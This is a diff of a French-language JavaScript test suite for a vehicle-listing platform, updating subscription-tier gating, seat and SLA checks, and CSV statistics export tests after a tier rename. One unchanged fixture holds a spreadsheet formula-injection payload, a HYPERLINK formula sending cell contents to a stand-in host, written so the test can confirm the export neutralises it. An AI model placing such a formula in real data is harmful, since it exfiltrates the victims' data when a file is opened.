@@ -52,16 +52,19 @@ describe("Matrice des fonctionnalités par palier", () => {
     expect(planOuvre("exportateur", "")).toBe(false);
   });
 
-  it("l'API est réservée au palier Exportateur, l'équipe démarre à Business", async () => {
+  it("l'API est réservée au Premium, l'équipe démarre au Pro", async () => {
     expect(planOuvre("business", "accesApi")).toBe(false);
     expect(planOuvre("exportateur", "accesApi")).toBe(true);
-    expect(planOuvre("individuel_plus", "multiUtilisateurs")).toBe(false);
+    expect(planOuvre("free", "multiUtilisateurs")).toBe(false);
     expect(planOuvre("business", "multiUtilisateurs")).toBe(true);
+    // Ancien Essentiel (plus vendu, 2026-12-11) = Pro : aucun abonné ne perd d'outil.
+    expect(planOuvre("individuel_plus", "multiUtilisateurs")).toBe(true);
   });
 
   it("les sièges et le délai de réponse progressent avec le palier", async () => {
     expect(seatsDuPlan("free")).toBe(1);
-    expect(seatsDuPlan("business")).toBeGreaterThan(seatsDuPlan("individuel_plus"));
+    expect(seatsDuPlan("business")).toBeGreaterThan(seatsDuPlan("free"));
+    expect(seatsDuPlan("individuel_plus")).toBe(seatsDuPlan("business"));
     expect(seatsDuPlan("exportateur")).toBeGreaterThan(seatsDuPlan("business"));
     expect(slaHeuresDuPlan("exportateur")).toBeLessThan(slaHeuresDuPlan("business"));
     expect(slaHeuresDuPlan("inconnu")).toBe(slaHeuresDuPlan("free"));
@@ -91,21 +94,21 @@ describe("planEffectif / planActifDe", () => {
 });
 
 describe("Export CSV des statistiques", () => {
-  it("refuse un palier Individuel+ — l'export commence à Business", async () => {
+  it("refuse le Pro — l'export des statistiques est Premium (2026-12-11)", async () => {
     const p = await createUser({ role: "partenaire" });
-    await abonner(p, "individuel_plus");
+    await abonner(p, "business");
     const { req, res } = mockReqRes({ user: p });
     await exportPartnerInsights(req, res);
     expect(res.statusCode).toBe(403);
     expect(res.body.code).toBe("PLAN_REQUIS");
     // Le refus doit nommer le palier qui débloque, sinon le partenaire ignore
     // quoi faire de cette information.
-    expect(res.body.message).toMatch(/Business/);
+    expect(res.body.message).toMatch(/Premium/);
   });
 
   it("produit un CSV avec en-tête, BOM et une ligne par annonce", async () => {
     const p = await createUser({ role: "partenaire" });
-    await abonner(p, "business");
+    await abonner(p, "exportateur");
     await createVehicleDoc({ owner: p._id, title: "Hilux double cabine", ville: "Abidjan" });
     await createVehicleDoc({ owner: p._id, title: "Duster", ville: "Abidjan" });
 
@@ -126,7 +129,7 @@ describe("Export CSV des statistiques", () => {
     // =HYPERLINK(...) exfiltre les cellules voisines vers un serveur tiers dès
     // que le partenaire ou l'administrateur ouvre son propre export.
     const p = await createUser({ role: "partenaire" });
-    await abonner(p, "business");
+    await abonner(p, "exportateur");
     await createVehicleDoc({ owner: p._id, title: '=HYPERLINK("https://evil.tld/"&A1,"Facture")' });
 
     const { req, res } = mockReqRes({ user: p });
@@ -138,7 +141,7 @@ describe("Export CSV des statistiques", () => {
 
   it("un titre contenant une virgule ne décale pas les colonnes", async () => {
     const p = await createUser({ role: "partenaire" });
-    await abonner(p, "business");
+    await abonner(p, "exportateur");
     await createVehicleDoc({ owner: p._id, title: "Hiace, 15 places", ville: "Abidjan" });
 
     const { req, res } = mockReqRes({ user: p });
